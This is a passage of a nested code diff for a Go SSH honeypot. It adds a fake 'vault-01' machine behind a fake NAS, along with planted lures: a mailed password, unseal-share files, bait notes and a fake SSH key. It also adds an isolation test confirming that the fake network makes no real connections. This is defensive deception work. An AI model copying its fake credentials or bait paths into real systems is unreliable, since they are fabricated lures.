@@ -1,0 +1,1857 @@
+diff --git a/internal/protocols/strategies/SSH/accounts.go b/internal/protocols/strategies/SSH/accounts.go
+index 55bf7c8..5b74570 100644
+--- a/internal/protocols/strategies/SSH/accounts.go
++++ b/internal/protocols/strategies/SSH/accounts.go
+@@ -372,6 +372,10 @@ func (fs *fakeFS) feedPending(line string) (string, bool) {
+ 	switch p.kind {
+ 	case "hop":
+ 		return fs.feedHop(line), true
++	case "unseal":
++		fs.pend = nil
++		out, ok := fs.vaultUnseal(line)
++		return fs.settle(p, out, ok), true
+ 	case "passwd":
+ 		rootFlow := fs.user == "root"
+ 		need := 2
+diff --git a/internal/protocols/strategies/SSH/fakefs.go b/internal/protocols/strategies/SSH/fakefs.go
+index b090a17..870af5c 100644
+--- a/internal/protocols/strategies/SSH/fakefs.go
++++ b/internal/protocols/strategies/SSH/fakefs.go
+@@ -103,18 +103,20 @@ type fakeFS struct {
+ 	stderr  bool     // the last owned cmd wrote to stderr only
+ 	visits  int      // logins so far
+ 
+-	m     *machineProfile   // the machine this is
+-	nas   bool              // the second machine (nas.go), reached from the first
+-	child *fakeFS           // the first machine's nas-01, made on first use
+-	pw    map[string]string // passwords of the second machine
+-	last  map[string]string // its last logins, as sshd greets with
+-	key   string            // the backup key as the owner left it
+-	hop   *hopReq           // a login on another machine, or another user, just worked (hop.go)
+-	leave bool              // the line typed ends this login
+-	rest  []step            // what follows an ssh or su on its line, for when it is over
+-	marks shellMarks        // what the line just run did, for the log
+-	shut  bool              // the firewall keeps strangers off port 22
+-	let   map[string]bool   // addresses the firewall lets in, already logged
++	m      *machineProfile   // the machine this is
++	nas    bool              // a machine behind the first one (nas.go, vault.go)
++	box    *innerBox         // which one, nil on the first
++	child  *fakeFS           // the next one: nas-01, then vault-01; made on first use
++	shares [][]byte          // keys given to the vault so far (vault.go)
++	pw     map[string]string // passwords of a machine behind the first
++	last   map[string]string // its last logins, as sshd greets with
++	key    string            // the backup key as the owner left it
++	hop    *hopReq           // a login on another machine, or another user, just worked (hop.go)
++	leave  bool              // the line typed ends this login
++	rest   []step            // what follows an ssh or su on its line, for when it is over
++	marks  shellMarks        // what the line just run did, for the log
++	shut   bool              // the firewall keeps strangers off port 22
++	let    map[string]bool   // addresses the firewall lets in, already logged
+ 
+ 	loops   int       // while loops running, one inside the other (loops.go)
+ 	loopEnd time.Time // when the outermost one is stopped
+@@ -234,6 +236,7 @@ systemctl restart ollama
+ nvidia-smi
+ cd /srv/invoices && ls -la
+ rsync -avz /srv/invoices/ backup@10.20.0.12:/backup/invoices/
++ssh backup@10.20.0.12
+ sudo journalctl -u nginx --since today
+ docker ps
+ vi /etc/nginx/sites-available/tools.conf
+@@ -1445,7 +1448,7 @@ unwrapped:
+ 	}
+ 	argv0 := args[0]
+ 	base := path.Base(argv0)
+-	if fs.nas && strings.Contains(argv0, "/") && nasHas[base] && sysDir(path.Dir(argv0)) {
++	if fs.nas && strings.Contains(argv0, "/") && fs.box.bins[base] && sysDir(path.Dir(argv0)) {
+ 		argv0 = base
+ 	}
+ 
+diff --git a/internal/protocols/strategies/SSH/fakefs_maze.go b/internal/protocols/strategies/SSH/fakefs_maze.go
+index 6180eef..06a3d7b 100644
+--- a/internal/protocols/strategies/SSH/fakefs_maze.go
++++ b/internal/protocols/strategies/SSH/fakefs_maze.go
+@@ -43,7 +43,7 @@ func mazeRand(p string) *rand.Rand {
+ // second one keeps, so a folder shows the same content on both.
+ func (fs *fakeFS) maze() string {
+ 	if fs.nas {
+-		return nasMaze
++		return fs.box.maze
+ 	}
+ 	return mazeRoot
+ }
+diff --git a/internal/protocols/strategies/SSH/fakefs_proc.go b/internal/protocols/strategies/SSH/fakefs_proc.go
+index df86ecc..ad50e07 100644
+--- a/internal/protocols/strategies/SSH/fakefs_proc.go
++++ b/internal/protocols/strategies/SSH/fakefs_proc.go
+@@ -52,7 +52,7 @@ func (fs *fakeFS) procNames() []string {
+ 	}
+ 	pids := basePids
+ 	if fs.nas {
+-		pids = nasPids()
++		pids = fs.box.pidList()
+ 	}
+ 	for _, p := range pids {
+ 		add(p)
+diff --git a/internal/protocols/strategies/SSH/hop.go b/internal/protocols/strategies/SSH/hop.go
+index c6f1133..71bf767 100644
+--- a/internal/protocols/strategies/SSH/hop.go
++++ b/internal/protocols/strategies/SSH/hop.go
+@@ -2,7 +2,8 @@
+ //
+ // From one fake machine to the next. The notes on the first one say a nightly
+ // copy goes to backup@10.20.0.12 with a key, so an intruder tries it: here it
+-// works, and lands on a second fake machine (nas.go). ssh is text like
++// works, and lands on a second fake machine (nas.go), and from there or from the
++// first on a third (vault.go). ssh is text like
+ // everything else in the shell: no address is contacted, no name resolved, no
+ // key or password checked against anything but the fake files.
+ package SSH
+@@ -32,6 +33,7 @@ type hopReq struct {
+ 	user    string // who it becomes
+ 	host    string // as typed, for the messages
+ 	ip      string
++	from    string // the address it comes from
+ 	cmd     string // one command instead of a shell
+ 	stdin   string
+ 	method  string // how sshd let it in
+@@ -42,14 +44,14 @@ type hopReq struct {
+ 
+ // shellMarks is what a line did that its text does not show, for the log.
+ type shellMarks struct {
+-	reached bool     // got onto the second machine
++	reached string   // the machine behind the first one it got onto
+ 	allow   []string // addresses newly let in by the fake firewall
+ 	locked  bool     // port 22 was just closed to strangers
+ }
+ 
+ // away: the line went elsewhere, or waits for a password to go there.
+ func (fs *fakeFS) away() bool {
+-	return fs.hop != nil || fs.leave || fs.pend != nil && fs.pend.hop != nil
++	return fs.hop != nil || fs.leave || fs.pend != nil && (fs.pend.hop != nil || fs.pend.kind == "unseal")
+ }
+ 
+ // ---------------- ssh ----------------
+@@ -136,9 +138,12 @@ func (fs *fakeFS) sshCmd(args []string, stdin string) (out string, ok, hit bool)
+ 	}
+ 	ip, _, _ := lanLookup(host)
+ 	if fs.nas && (host == "localhost" || strings.HasPrefix(host, "127.")) {
+-		ip = nasIP
++		ip = fs.m.LanIP
+ 	}
+ 	switch {
++	case fs.box == vaultBox && ip != vaultIP: // it takes logins and makes none
++		hopPause(8 * time.Second)
++		return fail("ssh: connect to host " + host + " port " + port + ": Connection timed out")
+ 	case ip == nasIP || ip == vaultIP:
+ 	case !fs.nas:
+ 		return "", true, false
+@@ -154,13 +159,13 @@ func (fs *fakeFS) sshCmd(args []string, stdin string) (out string, ok, hit bool)
+ 		return fail("ssh: connect to host " + host + " port " + port + ": Connection refused")
+ 	}
+ 
+-	h := &hopReq{user: user, host: host, ip: ip, cmd: strings.Join(args[min(i, len(args)):], " "), stdin: stdin, method: "publickey"}
++	h := &hopReq{user: user, host: host, ip: ip, from: fs.m.LanIP, cmd: strings.Join(args[min(i, len(args)):], " "), stdin: stdin, method: "publickey"}
+ 	for _, id := range ids {
+ 		if e := fs.get(id); e == nil || e.dir {
+ 			h.warn += "Warning: Identity file " + id + " not accessible: No such file or directory.\n"
+ 		}
+ 	}
+-	keyed := ip == nasIP && fs.keyOpens(user, ids)
++	keyed := fs.keyOpens(user, ip, ids)
+ 	if !fs.trusts(host, ip) {
+ 		switch {
+ 		case trust:
+@@ -253,16 +258,16 @@ func keyBlob(line string) string {
+ }
+ 
+ // keyOpens: one of the keys ssh would offer is in the user's authorized_keys on
+-// the second machine. The backup key works from wherever it was copied to; any
++// the machine at ip. The backup key works from wherever it was copied to; any
+ // other needs its .pub beside it.
+-func (fs *fakeFS) keyOpens(user string, ids []string) bool {
+-	nas := fs.nasHost()
+-	if nas != fs {
+-		nas.mu.Lock()
+-		defer nas.mu.Unlock()
+-	}
+-	auth := nas.ents[homeOf(user)+"/.ssh/authorized_keys"]
+-	if auth == nil || user != "root" && user != nasUser {
++func (fs *fakeFS) keyOpens(user, ip string, ids []string) bool {
++	to := fs.hostAt(ip)
++	if to != fs {
++		to.mu.Lock()
++		defer to.mu.Unlock()
++	}
++	auth := to.ents[homeOf(user)+"/.ssh/authorized_keys"]
++	if _, known := to.pw[user]; auth == nil || !known {
+ 		return false
+ 	}
+ 	ids = append(append([]string{}, ids...), "~/.ssh/id_rsa", "~/.ssh/id_ed25519")
+@@ -313,7 +318,11 @@ func (fs *fakeFS) feedHop(line string) string {
+ 		h.method = "password"
+ 		return added + ask(h.question())
+ 	}
+-	if (h.su || h.ip == nasIP) && fs.nasHost().opens(h.user, line, fs) {
++	to := fs
++	if !h.su {
++		to = fs.hostAt(h.ip)
++	}
++	if to.opens(h.user, line, fs) {
+ 		fs.pend = nil
+ 		out, ok := fs.arrive(h)
+ 		return fs.settle(p, out, ok)
+@@ -387,8 +396,8 @@ func (fs *fakeFS) opens(user, pw string, from *fakeFS) bool {
+ func (fs *fakeFS) arrive(h *hopReq) (string, bool) {
+ 	to := fs
+ 	if !h.su {
+-		to = fs.nasHost()
+-		fs.marks.reached = true
++		to = fs.hostAt(h.ip)
++		fs.marks.reached = to.m.Hostname
+ 	}
+ 	switch {
+ 	case h.cmd != "" || h.stdin != "":
+@@ -405,6 +414,12 @@ func (fs *fakeFS) arrive(h *hopReq) (string, bool) {
+ 			to.noteLogin(h, false)
+ 		}
+ 		out, ok := s.once(h.cmd, h.stdin)
++		if to != fs {
++			if to.marks.reached != "" { // and further on from there
++				fs.marks.reached = to.marks.reached
++			}
++			to.marks = shellMarks{}
++		}
+ 		return note + out, ok
+ 	case !fs.interactive:
+ 		if h.su {
+@@ -418,7 +433,7 @@ func (fs *fakeFS) arrive(h *hopReq) (string, bool) {
+ 
+ // newFrame is a login on `to` made from inside the shell.
+ func newFrame(to *fakeFS, h *hopReq, ip, cwd string) *shellSession {
+-	s := &shellSession{fs: to, user: h.user, ip: ip, cwd: homeOf(h.user), vars: shellVars(h.user, to.m), hop: h, answer: nasAnswer}
++	s := &shellSession{fs: to, user: h.user, ip: ip, cwd: homeOf(h.user), vars: shellVars(h.user, to.m), hop: h, answer: to.nasAnswer}
+ 	if h.user != "root" {
+ 		s.vars["PATH"] = "/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games"
+ 	}
+@@ -426,9 +441,12 @@ func newFrame(to *fakeFS, h *hopReq, ip, cwd string) *shellSession {
+ 		s.cwd = cwd
+ 	}
+ 	s.vars["PWD"] = s.cwd
++	if to.box == vaultBox {
++		s.vars["VAULT_ADDR"] = vaultAddr
++	}
+ 	if !h.su {
+-		s.vars["SSH_CLIENT"] = machine.LanIP + " 51844 22"
+-		s.vars["SSH_CONNECTION"] = machine.LanIP + " 51844 " + nasIP + " 22"
++		s.vars["SSH_CLIENT"] = h.from + " 51844 22"
++		s.vars["SSH_CONNECTION"] = h.from + " 51844 " + h.ip + " 22"
+ 	}
+ 	return s
+ }
+@@ -445,7 +463,7 @@ func (s *shellSession) once(cmd, stdin string) (string, bool) {
+ 	s.swapIn()
+ 	fs.hop, fs.leave, fs.stdin = nil, false, stdin
+ 	fs.vars["?"] = "0"
+-	out, _ := fs.execLocked(cmd, nasAnswer)
++	out, _ := fs.execLocked(cmd, fs.nasAnswer)
+ 	ok := fs.vars["?"] == "0"
+ 	old.swapIn()
+ 	fs.hop, fs.leave, fs.ans, fs.stdin = hop, leave, ans, in
+@@ -468,17 +486,20 @@ func (s *shellSession) greet() string {
+ 	if e := s.fs.ents["/etc/motd"]; e != nil {
+ 		motd = e.data
+ 	}
++	if e := s.fs.ents["/var/mail/"+s.user]; e != nil && e.size > 0 {
++		motd += "You have mail.\n"
++	}
+ 	m := s.fs.m
+ 	return "Linux " + m.Hostname + " " + m.KernelRel + " " + m.KernelVer + " " + m.Arch + "\n\n" + motd + s.fs.last[s.user]
+ }
+ 
+-// noteLogin records the login in the second machine's auth.log and, for a
++// noteLogin records the login in this machine's auth.log and, for a
+ // shell, as the one sshd mentions next time.
+ func (fs *fakeFS) noteLogin(h *hopReq, shell bool) {
+ 	now := time.Now()
+-	fs.addLogin(h.method, h.user, machine.LanIP)
++	fs.addLogin(h.method, h.user, h.from)
+ 	if shell {
+-		fs.last[h.user] = lastLogin(now, machine.LanIP)
++		fs.last[h.user] = lastLogin(now, h.from)
+ 	}
+ }
+ 
+@@ -519,7 +540,7 @@ func (s *shellSession) top() *shellSession {
+ // nested: exit leads back to another login, not out.
+ func (s *shellSession) nested() bool { return len(s.over) > 0 }
+ 
+-// where is user@host while the visitor is on the second machine.
++// where is user@host while the visitor is on a machine behind the first.
+ func (s *shellSession) where() string {
+ 	if t := s.top(); t.fs.nas {
+ 		return t.user + "@" + t.fs.m.Hostname
+@@ -528,7 +549,7 @@ func (s *shellSession) where() string {
+ }
+ 
+ // facts tells the log what the text of a command does not: where it was typed,
+-// that it reached the second machine, what it did to the first one's firewall.
++// which machine it reached, what it did to the first one's firewall.
+ func (s *shellSession) facts(where string) map[string]string {
+ 	m := map[string]string{}
+ 	if where != "" {
+@@ -537,8 +558,8 @@ func (s *shellSession) facts(where string) map[string]string {
+ 	if at := s.where(); at != "" {
+ 		m["at"] = at // where the next one will be
+ 	}
+-	if s.did.reached {
+-		m["reached"] = nasMachine.Hostname
++	if s.did.reached != "" {
++		m["reached"] = s.did.reached
+ 	}
+ 	if len(s.did.allow) > 0 {
+ 		m["fw_allow"] = strings.Join(s.did.allow, " ")
+@@ -584,7 +605,7 @@ func (s *shellSession) follow(out string, t *shellSession) string {
+ 		}
+ 		to := t.fs
+ 		if !h.su {
+-			to = t.fs.nasHost()
++			to = t.fs.hostAt(h.ip)
+ 		}
+ 		n := newFrame(to, h, s.ip, t.cwd)
+ 		n.interactive = true
+diff --git a/internal/protocols/strategies/SSH/isolation_test.go b/internal/protocols/strategies/SSH/isolation_test.go
+index 11aa61f..814375f 100644
+--- a/internal/protocols/strategies/SSH/isolation_test.go
++++ b/internal/protocols/strategies/SSH/isolation_test.go
+@@ -13,7 +13,7 @@ import (
+ // process, open a connection or resolve a name.
+ func TestFakeNetworkNeverTouchesTheRealOne(t *testing.T) {
+ 	dial := regexp.MustCompile(`net\.(Dial|Listen|Lookup|Resolve|DefaultResolver|Interface)|\bbridge[A-Z]`)
+-	for _, f := range []string{"firewall.go", "fakenet.go", "session.go", "hop.go", "nas.go"} {
++	for _, f := range []string{"firewall.go", "fakenet.go", "session.go", "hop.go", "nas.go", "vault.go"} {
+ 		src, err := os.ReadFile(f)
+ 		if err != nil {
+ 			t.Fatal(err)
+diff --git a/internal/protocols/strategies/SSH/nas.go b/internal/protocols/strategies/SSH/nas.go
+index 62514ea..4fd7af6 100644
+--- a/internal/protocols/strategies/SSH/nas.go
++++ b/internal/protocols/strategies/SSH/nas.go
+@@ -47,15 +47,50 @@ var nasMachine = &machineProfile{
+ 	CacheKB:    12288,
+ }
+ 
++// innerBox is what tells the machines behind the first one apart.
++type innerBox struct {
++	m          *machineProfile
++	user       string // who logs in there, next to root
++	uid        int
++	early      int64           // seconds it had been up when the first machine's clock started
++	bins, sbin map[string]bool // its programs, and which of them live in /usr/sbin
++	tty        string          // the visitor's terminal
++	shell      int             // pid of the visitor's sshd; its child and the shell follow
++	sshd       int             // pid of the one that listens
++	pids       int             // how many /proc shows
++	procs      []nasProc
++	disks      []nasDisk
++	mounts     string
++	load       string
++	units      map[string]string
++	maze       string   // where the archive that never ends is
++	private    []string // what only root reads, next to the usual
++	open       []string // what the user writes, next to home and /tmp
++	cmd        func(fs *fakeFS, base string, args []string, stdin string) (out string, ok, hit bool)
++}
++
++var nasBox = &innerBox{
++	m: nasMachine, user: nasUser, uid: nasUID, early: nasUptime, tty: "pts/1", shell: 21374, sshd: 774, pids: 206,
++	bins: nasHas, sbin: nasRootBins, procs: nasTable, disks: nasDisks, mounts: nasMounts, load: "0.08, 0.05, 0.01", units: nasUnits, maze: nasMaze, open: []string{"/backup/invoices", nasMaze},
++}
++
++func nameSet(s string) map[string]bool {
++	m := map[string]bool{}
++	for _, f := range strings.Fields(s) {
++		m[f] = true
++	}
++	return m
++}
++
+ // boot is when this machine started, in unix seconds.
+ func (fs *fakeFS) boot() int64 {
+-	if fs.nas {
+-		return bootEpoch() - nasUptime
++	if !fs.nas {
++		return bootEpoch()
+ 	}
+-	return bootEpoch()
++	return bootEpoch() - fs.box.early
+ }
+ 
+-// nasHost is the second machine as seen from this one. Called with fs.mu held,
++// nasHost is the second machine as seen from the first. Called with fs.mu held,
+ // except once it is known to exist.
+ func (fs *fakeFS) nasHost() *fakeFS {
+ 	if fs.nas {
+@@ -67,6 +102,34 @@ func (fs *fakeFS) nasHost() *fakeFS {
+ 	return fs.child
+ }
+ 
++// hostAt is the machine a login from here to ip lands on. Locks are only ever
++// taken inwards, first machine to third, so no login leads back.
++func (fs *fakeFS) hostAt(ip string) *fakeFS {
++	if fs.nas && ip == fs.m.LanIP {
++		return fs
++	}
++	nas := fs.nasHost()
++	if ip != vaultIP {
++		return nas
++	}
++	if nas != fs {
++		nas.mu.Lock()
++		defer nas.mu.Unlock()
++	}
++	if nas.child == nil {
++		nas.child = newVault(fs.whose)
++	}
++	return nas.child
++}
++
++// cameFrom is the address the visitor's login shows here.
++func (fs *fakeFS) cameFrom() string {
++	if f := strings.Fields(fs.vars["SSH_CLIENT"]); len(f) > 0 {
++		return f[0]
++	}
++	return machine.LanIP
++}
++
+ // ---------------- files ----------------
+ 
+ const nasRootHistory = `mdadm --detail /dev/md0
+@@ -93,7 +156,8 @@ const nasKeysNote = `Keys of the encrypted archives
+ 
+ - offline-*.gpg are the restore keys, encrypted for the ops key
+ - the ops key itself is NOT here: it lives on vault-01 (10.20.0.21), user ops
+-- vault-01 takes ssh from the admin range only, password from the accounting safe
++- unseal-2.txt is our share for the vault there, ops keeps another
++- the password of vault-01 comes by mail, to the user backup of this server
+ - after a restore put the key back and tell ops
+ `
+ 
+@@ -191,7 +255,7 @@ func newNAS(owner string) *fakeFS {
+ 	src := newFakeFSOf("root", "", owner)
+ 	now := time.Now()
+ 	fs := &fakeFS{
+-		m: nasMachine, nas: true, whose: owner, user: nasUser, cwd: "/home/" + nasUser,
++		m: nasMachine, nas: true, box: nasBox, whose: owner, user: nasUser, cwd: "/home/" + nasUser,
+ 		ents: map[string]*fakeEnt{}, born: time.Now().Unix(), nextPid: 21400 + rand.Intn(300),
+ 		vars: shellVars(nasUser, nasMachine), pw: map[string]string{nasUser: "", "root": ""},
+ 	}
+@@ -234,6 +298,13 @@ func newNAS(owner string) *fakeFS {
+ 	blob("/backup/keys/offline-2026.gpg", 3418, 2400000)
+ 	put("/backup/keys/vault-01.pub", "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIH7wPz3mQ9dKx2VnB8tLrE5sYcU1oGfJ4aZi6RkTq0Wb ops@vault-01\n", 31000000)
+ 
++	put("/backup/keys/unseal-2.txt", vaultShareFile(owner, 2), 20900000)
++	mailed := time.Unix(bootEpoch()-vaultBox.early+3700, 0)
++	put("/var/mail/backup", vaultMail(vaultPassword(owner), mailed), now.Unix()-mailed.Unix())
++	fs.ents["/var/mail/backup"].mode = "-rw-rw----"
++	dir("/var/spool/mail", 20900000)
++	fs.ents["/var/spool/mail/backup"] = fs.ents["/var/mail/backup"]
++
+ 	for _, h := range []string{"/root", "/home/backup"} {
+ 		blob(h+"/.bashrc", 3526, old)
+ 		blob(h+"/.profile", 807, old)
+@@ -387,7 +458,7 @@ func init() {
+ 
+ // has: typing the name runs something here.
+ func (fs *fakeFS) has(name string) bool {
+-	return nasHas[name] && (fs.user == "root" || !nasRootBins[name])
++	return fs.box.bins[name] && (fs.user == "root" || !fs.box.sbin[name])
+ }
+ 
+ // nasKeywords are the shell's own words the line runner handles as commands.
+@@ -403,12 +474,12 @@ var nasShell = func() map[string]bool {
+ 
+ // nasAnswer replaces the answer table: a command that got this far prints
+ // nothing if it exists and is not found if it does not.
+-func nasAnswer(cmdline string) (string, string) {
++func (fs *fakeFS) nasAnswer(cmdline string) (string, string) {
+ 	f := strings.Fields(cmdline)
+ 	if len(f) == 0 {
+ 		return "", "atlas-fakefs"
+ 	}
+-	if b := path.Base(f[0]); nasHas[b] || shellBuiltins[b] || nasShell[b] {
++	if b := path.Base(f[0]); fs.box.bins[b] || shellBuiltins[b] || nasShell[b] {
+ 		return "", "atlas-fakefs"
+ 	}
+ 	return notFound(cmdline), "atlas-fakefs"
+@@ -430,10 +501,10 @@ func (fs *fakeFS) denied(p string, write bool) bool {
+ 		}
+ 		return false
+ 	}
+-	if under("/root", "/etc/shadow", "/etc/ssl/private", "/lost+found", "/var/log/auth.log", "/var/log/syslog", "/var/log/btmp", "/var/log/private", "/var/lib/private") {
++	if under("/root", "/etc/shadow", "/etc/ssl/private", "/lost+found", "/var/log/auth.log", "/var/log/syslog", "/var/log/btmp", "/var/log/private", "/var/lib/private") || under(fs.box.private...) {
+ 		return true
+ 	}
+-	return write && !under(homeOf(fs.user), "/tmp", "/var/tmp", "/dev/shm", "/dev/null", "/backup/invoices", nasMaze)
++	return write && !under(homeOf(fs.user), "/tmp", "/var/tmp", "/dev/shm", "/dev/null", "/var/mail/"+fs.user) && !under(fs.box.open...)
+ }
+ 
+ // officeIDs are the first machine's ids, as its /etc/passwd and /etc/group say.
+@@ -456,12 +527,22 @@ func (fs *fakeFS) ownedBy(p string) (uid int, user string, gid int, group string
+ 		case under("/home/accounting"):
+ 			return 1001, "accounting", 1001, "accounting"
+ 		}
++	case strings.HasPrefix(p, "/tmp/") || strings.HasPrefix(p, "/var/tmp/") || strings.HasPrefix(p, "/dev/shm/"):
++		if fs.user != "root" {
++			return fs.box.uid, fs.box.user, fs.box.uid, fs.box.user
++		}
++	case fs.box == vaultBox:
++		if uid, u, gid, g, ok := vaultOwned(p); ok {
++			return uid, u, gid, g
++		}
++	case p == "/var/mail" || p == "/var/spool/mail":
++		return 0, "root", 8, "mail"
++	case p == "/var/mail/backup" || p == "/var/spool/mail/backup":
++		return nasUID, nasUser, 8, "mail"
+ 	case under("/home/backup"), under("/backup/invoices"), under(nasMaze):
+ 		return nasUID, nasUser, nasUID, nasUser
+ 	case under("/backup/keys"):
+ 		return 0, "root", nasUID, nasUser
+-	case fs.user != "root" && (strings.HasPrefix(p, "/tmp/") || strings.HasPrefix(p, "/var/tmp/") || strings.HasPrefix(p, "/dev/shm/")):
+-		return nasUID, nasUser, nasUID, nasUser
+ 	}
+ 	return 0, "root", 0, "root"
+ }
+@@ -492,7 +573,7 @@ func (fs *fakeFS) nasGate(args []string) (string, bool) {
+ 			}
+ 			return "", false
+ 		}
+-		if !nasHas[base] {
++		if !fs.box.bins[base] {
+ 			return "-bash: " + name + ": No such file or directory\n", true
+ 		}
+ 	} else if !fs.has(base) && !shellBuiltins[base] && !nasShell[base] {
+@@ -510,7 +591,7 @@ func (fs *fakeFS) nasGate(args []string) (string, bool) {
+ 	}
+ 	write := ""
+ 	switch base {
+-	case "echo", "printf", "ssh", "su", "pgrep", "pkill", "test", "[", "export", "basename", "dirname":
++	case "echo", "printf", "ssh", "su", "vault", "pgrep", "pkill", "test", "[", "export", "basename", "dirname":
+ 		return "", false
+ 	case "rm":
+ 		write = "rm: cannot remove '%s'"
+@@ -605,18 +686,22 @@ var nasTable = []nasProc{
+ 	{811, "root", "0.0", "0.0", 0, 0, "?", "S", "[nfsd]"},
+ 	{812, "root", "0.0", "0.0", 0, 0, "?", "S", "[nfsd]"},
+ 	{813, "root", "0.0", "0.0", 0, 0, "?", "S", "[nfsd]"},
++	// the admin, whose ssh w shows on the first machine
++	{18031, "root", "0.0", "0.0", 17768, 10924, "?", "Ss", "sshd: backup [priv]"},
++	{18037, "backup", "0.0", "0.0", 18028, 6644, "?", "S", "sshd: backup@pts/0"},
++	{18038, "backup", "0.0", "0.0", 7196, 3904, "pts/0", "Ss+", "-bash"},
+ }
+ 
+-// nasPids lists every PID the machine shows in /proc: the table and the
++// pidList lists every PID the machine shows in /proc: the table and the
+ // kernel's own threads.
+-func nasPids() []int {
+-	seen := map[int]bool{21380: true, 21388: true}
+-	for _, p := range nasTable {
++func (box *innerBox) pidList() []int {
++	seen := map[int]bool{box.shell + 6: true, box.shell + 14: true}
++	for _, p := range box.procs {
+ 		seen[p.pid] = true
+ 	}
+ 	r := rand.New(rand.NewSource(4309))
+-	for len(seen) < 206 {
+-		seen[4+r.Intn(580)] = true
++	for len(seen) < box.pids {
++		seen[4+r.Intn(box.sshd-194)] = true
+ 	}
+ 	var out []int
+ 	for p := range seen {
+@@ -627,24 +712,27 @@ func nasPids() []int {
+ }
+ 
+ func (fs *fakeFS) nasProcs(self string) []nasProc {
+-	out := append([]nasProc{}, nasTable...)
++	tty, pid := fs.box.tty, fs.box.shell
++	out := append([]nasProc{}, fs.box.procs...)
+ 	out = append(out,
+-		nasProc{21374, "root", "0.0", "0.0", 17768, 10988, "?", "Ss", "sshd: " + fs.user + " [priv]"},
+-		nasProc{21380, fs.user, "0.0", "0.0", 18028, 6720, "?", "S", "sshd: " + fs.user + "@pts/0"},
+-		nasProc{21388, fs.user, "0.0", "0.0", 7196, 3940, "pts/0", "Ss", "-bash"})
++		nasProc{pid, "root", "0.0", "0.0", 17768, 10988, "?", "Ss", "sshd: " + fs.user + " [priv]"},
++		nasProc{pid + 6, fs.user, "0.0", "0.0", 18028, 6720, "?", "S", "sshd: " + fs.user + "@" + tty},
++		nasProc{pid + 14, fs.user, "0.0", "0.0", 7196, 3940, tty, "Ss", "-bash"})
+ 	for _, p := range fs.procs {
+-		out = append(out, nasProc{p.pid, fs.user, "0.3", "0.1", 711220, 9120, "pts/0", "Sl", p.cmd})
++		out = append(out, nasProc{p.pid, fs.user, "0.3", "0.1", 711220, 9120, tty, "Sl", p.cmd})
+ 	}
+-	return append(out, nasProc{fs.nextPid + 40, fs.user, "0.0", "0.0", 11084, 4420, "pts/0", "R+", self})
++	return append(out, nasProc{fs.nextPid + 40, fs.user, "0.0", "0.0", 11084, 4420, tty, "R+", self})
+ }
+ 
+ // ---------------- answers ----------------
+ 
+-var nasDisks = []struct {
++type nasDisk struct {
+ 	dev, kind    string
+ 	blocks, used int64
+ 	mnt          string
+-}{
++}
++
++var nasDisks = []nasDisk{
+ 	{"udev", "devtmpfs", 16267148, 0, "/dev"},
+ 	{"tmpfs", "tmpfs", 3259488, 1204, "/run"},
+ 	{"/dev/nvme0n1p2", "ext4", 459851724, 4182236, "/"},
+@@ -678,7 +766,7 @@ func (fs *fakeFS) nasDF(args []string) string {
+ 		}
+ 	}
+ 	at := ""
+-	for _, d := range nasDisks {
++	for _, d := range fs.box.disks {
+ 		if only != "" && (only == d.mnt || d.mnt == "/" || strings.HasPrefix(only, d.mnt+"/")) && len(d.mnt) > len(at) || only == d.dev {
+ 			at = d.mnt
+ 		}
+@@ -692,7 +780,7 @@ func (fs *fakeFS) nasDF(args []string) string {
+ 		size, avail, w = "Size", "Avail", 5
+ 	}
+ 	fmt.Fprintf(&b, "%-15s%s %*s %*s %*s %4s %s\n", "Filesystem", t, w, size, w, used, w, avail, "Use%", "Mounted on")
+-	for _, d := range nasDisks {
++	for _, d := range fs.box.disks {
+ 		if only != "" && d.mnt != at {
+ 			continue
+ 		}
+@@ -715,7 +803,7 @@ func (fs *fakeFS) nasDF(args []string) string {
+ 
+ func (fs *fakeFS) upFor(now time.Time) string {
+ 	s := now.Unix() - fs.boot()
+-	return fmt.Sprintf(" %s up %d days, %2d:%02d,  1 user,  load average: 0.08, 0.05, 0.01", now.Format("15:04:05"), s/86400, s%86400/3600, s%3600/60)
++	return fmt.Sprintf(" %s up %d days, %2d:%02d,  %s,  load average: %s", now.Format("15:04:05"), s/86400, s%86400/3600, s%3600/60, map[bool]string{true: "2 users", false: "1 user"}[fs.box == nasBox], fs.box.load)
+ }
+ 
+ const nasLsblk = `NAME        MAJ:MIN RM   SIZE RO TYPE  MOUNTPOINTS
+@@ -825,6 +913,11 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 		return s + "\n", false, true
+ 	}
+ 	root := fs.user == "root"
++	if fs.box.cmd != nil {
++		if out, ok, hit := fs.box.cmd(fs, base, args, stdin); hit {
++			return out, ok, true
++		}
++	}
+ 	switch base {
+ 	case "exit", "logout", "quit":
+ 		if base == "quit" {
+@@ -860,8 +953,8 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 		n, g := 0, u
+ 		switch u {
+ 		case "root":
+-		case nasUser:
+-			n = nasUID
++		case fs.box.user:
++			n = fs.box.uid
+ 		default:
+ 			return fail("id: ‘" + u + "’: no such user")
+ 		}
+@@ -883,12 +976,13 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 		return fs.upFor(now) + "\n", true, true
+ 	case "w":
+ 		return fs.upFor(now) + "\nUSER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT\n" +
+-			fmt.Sprintf("%-8s pts/0    %-16s %s    0.00s  0.02s  0.00s w\n", fs.user, machine.LanIP, now.Format("15:04")), true, true
++			fs.adminHere("w") + fmt.Sprintf("%-8s %s    %-16s %s    0.00s  0.02s  0.00s w\n", fs.user, fs.box.tty, fs.cameFrom(), now.Format("15:04")), true, true
+ 	case "who":
+-		return fmt.Sprintf("%-8s pts/0        %s (%s)\n", fs.user, now.Format("2006-01-02 15:04"), machine.LanIP), true, true
++		return fs.adminHere("who") + fmt.Sprintf("%-8s %s        %s (%s)\n", fs.user, fs.box.tty, now.Format("2006-01-02 15:04"), fs.cameFrom()), true, true
+ 	case "last":
+ 		var b strings.Builder
+-		fmt.Fprintf(&b, "%-8s pts/0        %-16s %s   still logged in\n", fs.user, machine.LanIP, now.Format("Mon Jan _2 15:04"))
++		fmt.Fprintf(&b, "%-8s pts/1        %-16s %s   still logged in\n", fs.user, machine.LanIP, now.Format("Mon Jan _2 15:04"))
++		b.WriteString(fs.adminHere("last"))
+ 		t := now.AddDate(0, 0, -27)
